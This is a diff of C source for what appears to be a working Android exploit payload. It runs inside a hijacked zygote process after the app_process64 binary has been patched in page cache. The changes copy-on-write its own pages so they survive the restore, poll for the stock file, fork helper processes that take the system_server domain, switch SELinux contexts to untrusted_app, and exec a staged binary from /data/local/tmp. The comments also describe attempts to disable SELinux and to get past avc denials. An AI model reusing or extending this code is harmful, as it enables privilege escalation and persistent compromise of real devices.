@@ -362,6 +362,44 @@ static void kline(const char *s)
 	}
 }
 
+/* v2.8: privatize our own file-backed pages BEFORE go.sh restores.
+ * The restore's kTLS write rewrites app_process64's page cache in
+ * place; a process whose text lives in those pages dies with it
+ * (observed: payload A dies at every restore; v11 survived only
+ * because its whole image sat in one page that the restore's
+ * first-diff happened not to disturb). mprotect(RW) + write-back
+ * same byte = COW -> private copies the restore can never touch.
+ * zygote holds process { execmem } so mprotect back to RX is avc-clean. */
+static void cow_own_pages(void)
+{
+	long r;
+
+	/* LOAD1: vaddr 0x400000, filesz 0x1e03 -> pages 0x400000-0x401fff */
+	r = sc(226, 0x400000, 0x2000, 3, 0, 0, 0);	/* mprotect RW */
+	vstep("cow_rw_code", r);
+	if (r == 0) {
+		unsigned long a;
+
+		for (a = 0x400000; a < 0x402000; a += 0x1000) {
+			unsigned char *p = (unsigned char *)a;
+			unsigned char b = p[0];
+
+			p[0] = b;			/* write -> COW */
+		}
+		r = sc(226, 0x400000, 0x2000, 5, 0, 0, 0);	/* back to R|X */
+		vstep("cow_rx_code", r);
+	}
+	/* LOAD2: RW file-backed .data at 0x411e04 (4 bytes): a plain
+	 * write COWs it automatically (private mapping). */
+	{
+		unsigned char *p = (unsigned char *)0x411e04;
+		unsigned char b = *p;
+
+		*p = b;
+	}
+	vapp("cow done\n");
+}
+
 /*
  * HELPER: lands uid1000 + system_server domain (all three transitions
  * policy-verified), then opens two channels:
@@ -477,7 +515,7 @@ static void v2_container(void)
 	int pr[2];
 
 	(void)sc(157, 0, 0, 0, 0, 0, 0);	/* setsid */
-	vpath = "/sdcard/v2c.log";
+	vpath = "/sdcard/v2p.log";
 	vapp("v2 container start\n");
 	kline("v2c: start\n");
 	vfile(vpath);
@@ -755,11 +793,85 @@ void pw_main(unsigned long entry_sp)
 		vpath = "/sdcard/v2p.log";
 		kline("v2: parent in zygote\n");
 		vfile(vpath);
+		cow_own_pages();	/* before go.sh's restore */
 
 		/* (v11's /sys/fs/selinux/disable write removed in v12:
 		 * CONFIG_SECURITY_SELINUX_DISABLE is not set — the file's
 		 * handler is compiled out, the write never did anything.) */
 
+		/* v2.7 TWO-STAGE: poll until go.sh has RESTORED the file
+		 * (e_type 03). We deliberately fork NOTHING while patched:
+		 * the restore's kTLS write poisons live instruction pages
+		 * (skip-restore experiment) — so the payload itself must be
+		 * the only process riding out the restore, exactly like v11.
+		 * Once stock: fork the three children (they are born AFTER
+		 * the restore, so they can never be killed by it), then
+		 * execve the real zygote from /system/bin — stock file =
+		 * zygote_exec type = avc-clean, the v11-proven handoff. */
+		{
+			int polls = 0;
+			int rescued = 0;
+
+			for (;;) {
+				int fd = (int)sc(56, AT_FDCWD,
+						  (ul)"/system/bin/app_process64",
+						  0, 0, 0, 0);
+
+				if (fd >= 0) {
+					unsigned char t[2];
+
+					if (sc(67, (ul)fd, (ul)t, 2, 16, 0, 0) == 2 &&
+					    t[0] != 2) {
+						(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
+						break;	/* RESTORED (ET_DYN) */
+					}
+					(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
+				}
+				polls++;
+				/* v2.10 SELF-RESCUE at 15s: manual crasher clicks have no gosh;
+				 * hasn't come after 60s, do it OURSELVES: fork a
+				 * child, dyntransition to untrusted_app (proven
+				 * link; appdomain holds ALL perms on
+				 * shell_data_file incl execute, uid0 clears DAC
+				 * traverse) and exec u466 dwrap .orig. Without
+				 * this, a dead gosh leaves the phone with NO
+				 * zygote and NO system_server for minutes —
+				 * repeated occurrences trip Huawei's rescue
+				 * (eRecovery). The framework must never depend
+				 * on the launcher script being alive. */
+				if (polls == 2 && !rescued) {
+					long c = sc(220, 17, 0, 0, 0, 0, 0);
+
+					rescued = 1;
+					if (c == 0) {
+						char *a[6];
+
+						(void)sc(157, 0, 0, 0, 0, 0, 0);
+						setcon_untrusted();
+						a[0] = (char *)"u466";
+						a[1] = (char *)"dwrap";
+						a[2] = (char *)"/system/bin/app_process64";
+						a[3] = (char *)"/data/local/tmp/.orig";
+						a[4] = (char *)"0";
+						a[5] = 0;
+						sc(221, (ul)"/data/local/tmp/u466",
+						   (ul)a, envp_ul, 0, 0, 0);
+						sc(93, 127, 0, 0, 0, 0, 0);
+					}
+				}
+				{
+					long ts[2];
+
+					ts[0] = 1;
+					ts[1] = 0;
+					(void)sc(101, (ul)ts, 0, 0, 0, 0, 0);
+				}
+			}
+		}
+
+		/* stock confirmed: fork the probe children, then exec the
+		 * real zygote in this very process (init never sees a
+		 * service stop, so it kills NOTHING). */
 		r = sc(220, 17, 0, 0, 0, 0, 0);	/* fork */
 		if (r == 0) {
 			(void)sc(157, 0, 0, 0, 0, 0, 0);	/* setsid */
@@ -770,102 +882,31 @@ void pw_main(unsigned long entry_sp)
 		kline("v2: forked server\n");
 		vfile(vpath);
 
-		/* v2 probes: both forked from this zygote stage (full caps,
-		 * sys_admin/setuid/dac held here — nowhere else). */
 		r = sc(220, 17, 0, 0, 0, 0, 0);	/* fork */
 		if (r == 0)
 			v2_helper();		/* never returns */
 		kline("v2: forked helper\n");
 		vfile(vpath);
+
 		r = sc(220, 17, 0, 0, 0, 0, 0);	/* fork */
 		if (r == 0)
 			v2_container();		/* never returns */
-		kline("v2: forked container, polling\n");
+		kline("v2: forked container\n");
 		vfile(vpath);
-		/* v2.4: NO RESTORE DEPENDENCY. The dwrap restore was
-		 * observed to kill every payload process (its UAF write
-		 * poisons the live instruction pages of the patched file
-		 * in page cache - skip-restore experiment, 18:04). The
-		 * patch is page-cache only: REBOOT returns stock. So:
-		 * give the children a moment to finish their binds, then
-		 * exec the REAL zygote from the saved original in this
-		 * very process (init never sees a service stop). */
+
+		/* give the children a moment to set up, then become the
+		 * real zygote (file is stock now). */
 		{
 			long ts[2];
 
-			ts[0] = 2;
+			ts[0] = 1;
 			ts[1] = 0;
 			(void)sc(101, (ul)ts, 0, 0, 0, 0, 0);
 		}
-		/* v2.5: exec the real zygote from a zygote-EXECUTABLE
-		 * label. Direct .orig exec = avc-denied (shell_data_file
-		 * has no execute for zygote; that's why v2.4 fell into
-		 * the poll loop and never started the framework).
-		 * Copy into /data/dalvik-cache: zygote holds ALL perms
-		 * on dalvikcache_data_file (incl execute), creates there
-		 * inherit that type (no transition rule), and it can read
-		 * .orig (shell_data_file read is proven by the exit-file
-		 * poll). */
-		{
-			int sfd = (int)sc(56, AT_FDCWD, (ul)"/data/local/tmp/.orig",
-					   0, 0, 0, 0);	/* O_RDONLY */
-			int dfd = (int)sc(56, AT_FDCWD,
-					  (ul)"/data/dalvik-cache/.zyg",
-					  O_WRT, 0700, 0, 0);
-
-			if (sfd >= 0 && dfd >= 0) {
-				char b[4096];
-				long n;
-
-				for (;;) {
-					n = sc(63, (ul)sfd, (ul)b, 4096, 0, 0, 0);
-					if (n <= 0)
-						break;
-					if (sc(64, (ul)dfd, (ul)b, (ul)n, 0, 0, 0)
-					    != n)
-						break;
-				}
-				(void)sc(57, (ul)sfd, 0, 0, 0, 0, 0);
-				(void)sc(57, (ul)dfd, 0, 0, 0, 0, 0);
-				sc(221, (ul)"/data/dalvik-cache/.zyg",
-				   argv_ul, envp_ul, 0, 0, 0);
-				/* exec failed: fall through */
-			} else {
-				if (sfd >= 0)
-					(void)sc(57, (ul)sfd, 0, 0, 0, 0, 0);
-				if (dfd >= 0)
-					(void)sc(57, (ul)dfd, 0, 0, 0, 0, 0);
-			}
-		}
-		sc(221, (ul)"/data/local/tmp/.orig", argv_ul, envp_ul,
+		sc(221, (ul)"/system/bin/app_process64", argv_ul, envp_ul,
 		   0, 0, 0);
-		/* .orig missing/unexecutable: fall back to the old
-		 * e_type poll on the system path (restore-based). */
-		for (;;) {
-			int fd = (int)sc(56, AT_FDCWD,
-					  (ul)"/system/bin/app_process64",
-					  0, 0, 0, 0);
-
-			if (fd >= 0) {
-				unsigned char t[2];
-
-				if (sc(67, (ul)fd, (ul)t, 2, 16, 0, 0) == 2 &&
-				    t[0] != 2) {
-					(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
-					sc(221, (ul)"/system/bin/app_process64",
-					   argv_ul, envp_ul, 0, 0, 0);
-				} else {
-					(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
-				}
-			}
-			{
-				long ts[2];
-
-				ts[0] = 1;
-				ts[1] = 0;
-				(void)sc(101, (ul)ts, 0, 0, 0, 0, 0);
-			}
-		}
+		/* exec failed: hang with children alive */
+		hang();
 	}
 
 	/*
